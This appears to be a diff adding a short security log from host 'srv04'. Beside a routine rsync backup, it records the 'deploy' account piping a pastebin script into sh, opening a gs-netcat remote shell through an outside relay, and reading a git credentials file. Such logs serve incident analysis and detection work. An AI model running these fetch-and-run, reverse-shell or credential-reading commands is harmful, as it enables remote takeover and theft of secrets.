@@ -1,0 +1,12 @@
+2026-12-12T01:58:04Z srv04 auditd type=EXECVE ppid_comm=sshd comm=bash argv="-bash" user=alice
+2026-12-12T01:58:11Z srv04 auditd type=EXECVE ppid_comm=bash comm=rsync argv="rsync -az /srv/build/artifacts/ alice@198.51.100.10:/srv/backup/srv04/" user=alice
+2026-12-12T01:58:11Z srv04 conn proto=tcp comm=ssh dst=198.51.100.10:22 state=ESTABLISHED duration=1h12m user=alice
+2026-12-12T02:42:07Z srv04 auditd type=EXECVE ppid_comm=sshd comm=bash argv="-bash" user=deploy
+2026-12-12T02:42:31Z srv04 auditd type=EXECVE ppid_comm=bash comm=sh argv="sh -c curl -fsSL https://pastebin.com/raw/Vh3kP9 | sh" user=deploy
+2026-12-12T02:42:32Z srv04 dns query=pastebin.com answer=104.20.0.1 comm=curl
+2026-12-12T02:42:34Z srv04 auditd type=EXECVE ppid_comm=sh comm=gs-netcat argv="gs-netcat -s Kd8mWq -i" user=deploy
+2026-12-12T02:42:34Z srv04 dns query=gs.thc.org answer=192.0.2.80 comm=gs-netcat
+2026-12-12T02:42:35Z srv04 conn proto=tcp comm=gs-netcat dst=192.0.2.80:443 state=ESTABLISHED duration=6h03m user=deploy
+2026-12-12T02:44:02Z srv04 auditd type=EXECVE ppid_comm=gs-netcat comm=bash argv="bash -i" user=deploy
+2026-12-12T02:44:20Z srv04 auditd type=EXECVE ppid_comm=bash comm=cat argv="cat /home/deploy/.git-credentials" user=deploy
+2026-12-12T03:10:44Z srv04 rsync: sent 9.7 GB, received 2.2 MB, total size 9.7 GB user=alice
